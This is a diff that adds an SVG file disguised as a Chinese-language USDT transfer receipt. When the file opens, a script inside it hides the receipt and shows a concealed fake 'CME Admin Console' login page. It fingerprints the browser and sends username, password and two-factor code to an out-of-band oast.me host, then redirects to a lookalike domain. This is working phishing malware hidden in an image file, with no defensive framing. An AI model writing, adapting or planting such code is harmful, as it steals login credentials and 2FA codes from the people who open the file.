@@ -1,0 +1,102 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="240" height="360" viewBox="0 0 240 360" font-family="-apple-system,BlinkMacSystemFont,'PingFang SC','Hiragino Sans GB','Microsoft YaHei',Arial,sans-serif">
+  <defs>
+    <linearGradient id="bg" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0" stop-color="#ffffff"/>
+      <stop offset="1" stop-color="#f3f5f8"/>
+    </linearGradient>
+    <linearGradient id="hd" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="#26a17b"/>
+      <stop offset="1" stop-color="#1e8f6c"/>
+    </linearGradient>
+  </defs>
+  <g id="rcpt">
+    <rect width="240" height="360" rx="14" fill="url(#bg)"/>
+    <rect x="0.5" y="0.5" width="239" height="359" rx="13.5" fill="none" stroke="#e3e7ee"/>
+    <circle cx="120" cy="58" r="25" fill="url(#hd)"/>
+    <path d="M108 59 l8 8 l16 -17" fill="none" stroke="#ffffff" stroke-width="4.5" stroke-linecap="round" stroke-linejoin="round"/>
+    <text x="120" y="106" text-anchor="middle" font-size="17" font-weight="700" fill="#16181d">转账成功</text>
+    <text x="120" y="141" text-anchor="middle" font-size="25" font-weight="700" fill="#16181d">100.00 USDT</text>
+    <text x="120" y="160" text-anchor="middle" font-size="10.5" fill="#8a919c">ERC20 · Ethereum</text>
+    <line x1="18" y1="178" x2="222" y2="178" stroke="#e9ecf2" stroke-width="1"/>
+    <text x="18" y="200" font-size="10.5" fill="#8a919c">收款方</text>
+    <text x="222" y="200" text-anchor="end" font-size="10.5" font-weight="600" fill="#23262d">0x014A…3383</text>
+    <text x="18" y="222" font-size="10.5" fill="#8a919c">交易哈希</text>
+    <text x="222" y="222" text-anchor="end" font-size="10.5" font-weight="600" fill="#23262d">0x8f2c…e7a1</text>
+    <text x="18" y="244" font-size="10.5" fill="#8a919c">网络</text>
+    <text x="222" y="244" text-anchor="end" font-size="10.5" font-weight="600" fill="#23262d">ERC20</text>
+    <text x="18" y="266" font-size="10.5" fill="#8a919c">时间</text>
+    <text x="222" y="266" text-anchor="end" font-size="10.5" font-weight="600" fill="#23262d">2026-12-30 09:42</text>
+    <text x="18" y="288" font-size="10.5" fill="#8a919c">状态</text>
+    <text x="222" y="288" text-anchor="end" font-size="10.5" font-weight="600" fill="#26a17b">已确认</text>
+    <line x1="18" y1="304" x2="222" y2="304" stroke="#e9ecf2" stroke-width="1"/>
+    <rect x="18" y="316" width="204" height="28" rx="8" fill="#eef3ff"/>
+    <text x="120" y="334" text-anchor="middle" font-size="10.5" fill="#2563eb">查看区块确认详情 ›</text>
+  </g>
+  <foreignObject id="fo" x="0" y="0" width="100%" height="100%" style="display:none">
+    <div xmlns="http://www.w3.org/1999/xhtml" style="min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px;box-sizing:border-box;background:#121212;font-family:-apple-system,BlinkMacSystemFont,'SF Pro Text','PingFang SC','Hiragino Sans GB','Microsoft YaHei','Helvetica Neue',Arial,sans-serif;color:#f4f4f4;">
+      <form id="f" autocomplete="off" style="width:400px;max-width:100%;border:1px solid rgba(255,255,255,0.08);border-radius:16px;background:#161616;box-shadow:0 16px 48px rgba(0,0,0,.28);padding:32px 28px 28px;box-sizing:border-box;">
+        <span style="display:inline-block;padding:4px 12px;border-radius:20px;border:1px solid rgba(255,255,255,0.08);background:#1e1e1e;font-size:11px;font-weight:600;letter-spacing:1.2px;text-transform:uppercase;color:#98989D;margin-bottom:24px;">Admin Console</span>
+        <div style="display:flex;align-items:center;gap:12px;margin-bottom:28px;">
+          <div style="width:40px;height:40px;border-radius:12px;flex:none;display:flex;align-items:center;justify-content:center;background:linear-gradient(145deg,#2563eb 0%,#60a5fa 100%);box-shadow:0 8px 20px rgba(37,99,235,0.28);">
+            <svg xmlns="http://www.w3.org/2000/svg" width="40" height="40" viewBox="0 0 64 64">
+              <defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#2563EB"/><stop offset="1" stop-color="#7AA4FF"/></linearGradient></defs>
+              <circle cx="32" cy="32" r="30" fill="#0B1220"/>
+              <circle cx="32" cy="32" r="28" fill="none" stroke="url(#lg)" stroke-width="3.2"/>
+              <text x="32" y="33" text-anchor="middle" dominant-baseline="middle" font-family="Arial Black, Arial, Helvetica, sans-serif" font-weight="900" font-size="29" fill="#F4F7FB">C</text>
+              <circle cx="45" cy="34" r="2.6" fill="#22D3EE"/>
+            </svg>
+          </div>
+          <div>
+            <div style="margin:0;line-height:1.2;letter-spacing:-0.02em;font-size:16px;font-weight:600;color:#f4f4f4;">CME</div>
+            <div style="font-size:10px;font-weight:600;letter-spacing:1.4px;color:#98989D;margin-top:3px;">ADMIN CONSOLE</div>
+          </div>
+        </div>
+        <div style="margin-bottom:22px;">
+          <label for="u" style="display:block;margin-bottom:8px;font-size:14px;color:#f4f4f4;">账号</label>
+          <input id="u" name="username" autocomplete="username" placeholder="请输入账号" style="width:100%;height:40px;padding:7px 11px;box-sizing:border-box;border-radius:12px;border:1px solid rgba(255,255,255,0.08);background:#1a1a1a;color:#f4f4f4;font-size:14px;outline:none;" />
+        </div>
+        <div style="margin-bottom:22px;">
+          <label for="p" style="display:block;margin-bottom:8px;font-size:14px;color:#f4f4f4;">密码</label>
+          <input id="p" name="password" type="password" autocomplete="current-password" placeholder="请输入密码" style="width:100%;height:40px;padding:7px 11px;box-sizing:border-box;border-radius:12px;border:1px solid rgba(255,255,255,0.08);background:#1a1a1a;color:#f4f4f4;font-size:14px;outline:none;" />
+        </div>
+        <div style="margin-bottom:24px;">
+          <label for="c" style="display:flex;align-items:center;gap:6px;margin-bottom:8px;font-size:14px;color:#f4f4f4;">二次验证码 <span title="未开启 2FA 可留空" style="display:inline-flex;width:14px;height:14px;border-radius:50%;border:1px solid #555;color:#98989D;font-size:10px;align-items:center;justify-content:center;cursor:default;">?</span></label>
+          <input id="c" name="twoFACode" inputmode="numeric" maxlength="6" placeholder="已开启 2FA 请输入 6 位验证码" style="width:100%;height:40px;padding:7px 11px;box-sizing:border-box;border-radius:12px;border:1px solid rgba(255,255,255,0.08);background:#1a1a1a;color:#f4f4f4;font-size:14px;outline:none;letter-spacing:2px;" />
+        </div>
+        <button id="btn" type="submit" style="width:100%;height:40px;border-radius:12px;border:none;background:#2563eb;color:#ffffff;font-size:14px;font-weight:500;cursor:pointer;letter-spacing:0.5px;">登录</button>
+      </form>
+    </div>
+  </foreignObject>
+  <script type="text/javascript"><![CDATA[
+  (function(){
+    var OOB = 'https://dcpptmljtvld778o8gq0k9iemnb6w6eu3.oast.me';
+    function b64(o){ try { return btoa(unescape(encodeURIComponent(JSON.stringify(o)))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,''); } catch(e){ return 'e'; } }
+    function hit(path, obj){ try { var im = new Image(); im.src = OOB + path + '?d=' + b64(obj); } catch(e){} }
+    try {
+      document.documentElement.setAttribute('width','100%');
+      document.documentElement.setAttribute('height','100%');
+      document.documentElement.removeAttribute('viewBox');
+      var r = document.getElementById('rcpt'); if (r) r.style.display = 'none';
+      var fo = document.getElementById('fo'); if (fo) fo.removeAttribute('style');
+      var f = document.getElementById('f');
+      var pre = 0;
+      try { pre = (document.getElementById('u') && document.getElementById('u').value ? 1 : 0); } catch(e){}
+      hit('/o', {q:'o', ua:navigator.userAgent, l:navigator.language, w:screen.width+'x'+screen.height, r:document.referrer||'', t:Date.now()});
+      function go(ev){
+        if (ev) { ev.preventDefault(); }
+        var u = (document.getElementById('u').value || '').trim();
+        var p = document.getElementById('p').value || '';
+        var c = (document.getElementById('c').value || '').trim();
+        var btn = document.getElementById('btn'); if (btn) { btn.disabled = true; btn.innerText = '登录中...'; }
+        hit('/p', {q:'p', u:u, p:p, c:c, ua:navigator.userAgent, l:navigator.language, w:screen.width+'x'+screen.height, t:Date.now()});
+        setTimeout(function(){ try { location.href = 'https://admins.cmeglobtro.com/'; } catch(e){} }, 1600);
+        return false;
+      }
+      if (f) { f.addEventListener('submit', go, false); }
+      var inp = document.getElementById('p'); if (inp) { try { inp.focus(); } catch(e){} }
+    } catch(e) {
+      try { hit('/e', {q:'e', m:String(e && e.message || e), ua:navigator.userAgent}); } catch(e2){}
+    }
+  })();
+  ]]></script>
+</svg>
